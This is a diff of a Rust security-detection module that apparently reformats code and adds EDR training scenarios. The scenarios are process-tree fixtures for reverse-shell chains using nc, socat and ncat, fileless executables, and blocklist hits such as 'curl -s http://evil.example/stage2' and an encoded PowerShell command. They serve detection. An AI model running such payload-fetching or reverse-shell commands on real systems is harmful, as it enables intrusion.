@@ -23,6 +23,7 @@
 //! except the explicit file/db operations each function's name says it does.
 
 pub mod agentsec;
+pub mod clones;
 pub mod evtx;
 pub mod regex_lite;
 pub mod sigma_rule;
@@ -391,9 +392,7 @@ fn rule_declaration_starts(src: &str) -> Vec<usize> {
                 in_regex = true;
                 i += 1;
             }
-            b'r' if src[i..].starts_with("rule ")
-                && (i == 0 || !is_ident_byte(bytes[i - 1])) =>
-            {
+            b'r' if src[i..].starts_with("rule ") && (i == 0 || !is_ident_byte(bytes[i - 1])) => {
                 i += "rule ".len();
                 starts.push(i);
             }
@@ -1290,23 +1289,68 @@ fn edr_category_training_examples() -> Vec<Example<AttackCategory>> {
     // (snapshot TSV, target pid, blocklist, real-or-synthetic tag)
     let scenarios: &[(&str, &str, &[&str], &str)] = &[
         // REAL — verbatim from `edr_pass_isolates_a_reverse_shell_ancestry`.
-        ("1\t0\tsystemd\t\n2\t1\tnginx\t\n3\t2\tbash\t\n4\t3\tnc\t\n", "4", &[], "REAL"),
+        (
+            "1\t0\tsystemd\t\n2\t1\tnginx\t\n3\t2\tbash\t\n4\t3\tnc\t\n",
+            "4",
+            &[],
+            "REAL",
+        ),
         // SYNTHETIC — different server/shell/net-tool triplet, same completed
         // chain shape as the REAL example above (`is_server`/`is_shell`/
         // `is_net_tool` are the real, unmodified lists).
-        ("1\t0\tsystemd\t\n2\t1\tsshd\t\n3\t2\tzsh\t\n4\t3\tsocat\t\n", "4", &[], "SYNTHETIC"),
-        ("1\t0\tsystemd\t\n2\t1\tapache2\t\n3\t2\tdash\t\n4\t3\tncat\t\n", "4", &[], "SYNTHETIC"),
+        (
+            "1\t0\tsystemd\t\n2\t1\tsshd\t\n3\t2\tzsh\t\n4\t3\tsocat\t\n",
+            "4",
+            &[],
+            "SYNTHETIC",
+        ),
+        (
+            "1\t0\tsystemd\t\n2\t1\tapache2\t\n3\t2\tdash\t\n4\t3\tncat\t\n",
+            "4",
+            &[],
+            "SYNTHETIC",
+        ),
         // SYNTHETIC — fileless exe (deleted inode), no completed kill chain.
-        ("1\t0\tsystemd\t\n2\t1\t/usr/bin/updater (deleted)\t\n", "2", &[], "SYNTHETIC"),
+        (
+            "1\t0\tsystemd\t\n2\t1\t/usr/bin/updater (deleted)\t\n",
+            "2",
+            &[],
+            "SYNTHETIC",
+        ),
         // SYNTHETIC — memfd fileless variant.
-        ("1\t0\tsystemd\t\n2\t1\tmemfd:payload\t\n", "2", &[], "SYNTHETIC"),
+        (
+            "1\t0\tsystemd\t\n2\t1\tmemfd:payload\t\n",
+            "2",
+            &[],
+            "SYNTHETIC",
+        ),
         // SYNTHETIC — world-writable origin alone, no kill chain, no intel hit.
-        ("1\t0\tsystemd\t\n2\t1\t/tmp/agent-updater\t\n", "2", &[], "SYNTHETIC"),
-        ("1\t0\tsystemd\t\n2\t1\t/dev/shm/loader\t\n", "2", &[], "SYNTHETIC"),
+        (
+            "1\t0\tsystemd\t\n2\t1\t/tmp/agent-updater\t\n",
+            "2",
+            &[],
+            "SYNTHETIC",
+        ),
+        (
+            "1\t0\tsystemd\t\n2\t1\t/dev/shm/loader\t\n",
+            "2",
+            &[],
+            "SYNTHETIC",
+        ),
         // SYNTHETIC — threat-intel hit alone (blocklist IOC substring in cmd),
         // clean exe path, no kill chain.
-        ("1\t0\tsystemd\t\n2\t1\tcurl\tcurl -s http://evil.example/stage2\n", "2", &["evil.example"], "SYNTHETIC"),
-        ("1\t0\tsystemd\t\n2\t1\tpowershell\tpowershell -enc badbeef\n", "2", &["badbeef"], "SYNTHETIC"),
+        (
+            "1\t0\tsystemd\t\n2\t1\tcurl\tcurl -s http://evil.example/stage2\n",
+            "2",
+            &["evil.example"],
+            "SYNTHETIC",
+        ),
+        (
+            "1\t0\tsystemd\t\n2\t1\tpowershell\tpowershell -enc badbeef\n",
+            "2",
+            &["badbeef"],
+            "SYNTHETIC",
+        ),
     ];
     scenarios
         .iter()
@@ -1685,10 +1729,6 @@ pub fn parse_lint_rules(src: &str) -> LintRules {
     r
 }
 
-fn is_ident_byte(b: u8) -> bool {
-    b.is_ascii_alphanumeric() || b == b'_'
-}
-
 fn ident_tokens(data: &[u8], ls: usize, e: usize) -> Vec<String> {
     let mut out = Vec::new();
     let mut i = ls;
@@ -1974,13 +2014,16 @@ impl SecDb {
     fn load(path: &Path) -> Result<Self> {
         let mut rows: hashtrinity::Table<(String, String), String> = hashtrinity::Table::new();
         if let Ok(bytes) = std::fs::read(path) {
-            let all: Vec<(String, String, String)> = serde_json::from_slice(&bytes)
-                .context("decoding sec kv store")?;
+            let all: Vec<(String, String, String)> =
+                serde_json::from_slice(&bytes).context("decoding sec kv store")?;
             for (ns, key, value) in all {
                 rows.put((ns, key), value);
             }
         }
-        Ok(Self { rows, path: path.to_path_buf() })
+        Ok(Self {
+            rows,
+            path: path.to_path_buf(),
+        })
     }
 
     fn persist(&self) -> Result<()> {
@@ -2013,7 +2056,9 @@ pub async fn open_sec_db(path: &Path) -> Result<SharedSecDb> {
 
 pub async fn kv_set(db: &SharedSecDb, ns: &str, key: &str, value: &str) -> Result<()> {
     let mut guard = db.lock().unwrap();
-    guard.rows.put((ns.to_string(), key.to_string()), value.to_string());
+    guard
+        .rows
+        .put((ns.to_string(), key.to_string()), value.to_string());
     guard.persist()
 }
 
@@ -2860,7 +2905,12 @@ mod tests {
         let state = edr_category_state(
             "nc",
             &["killchain".to_string()],
-            &["systemd".to_string(), "nginx".to_string(), "bash".to_string(), "nc".to_string()],
+            &[
+                "systemd".to_string(),
+                "nginx".to_string(),
+                "bash".to_string(),
+                "nc".to_string(),
+            ],
         );
         // Warm-up: pays the one-time `Engine::distill` cost, outside the timed section.
         let _ = edr_category_engine().decide(&state);
@@ -2996,7 +3046,12 @@ mod tests {
         assert!(!dir.exists());
         let pool = open_sec_db(&dir).await.unwrap();
         kv_set(&pool, "findings", "k", "v").await.unwrap();
-        assert!(dir.join("sangsec.db").exists());
+        assert!(
+            dir.join("sangsec.kv.json").exists(),
+            "open_sec_db must lay down the kv store at the documented name \
+             (`<db>/sangsec.kv.json`, see open_sec_db) — this test still asserted \
+             the old `sangsec.db` and had been failing"
+        );
         let _ = std::fs::remove_dir_all(
             std::path::PathBuf::from(env!("CARGO_MANIFEST_DIR"))
                 .join("target-scratch-sangsec-nested"),
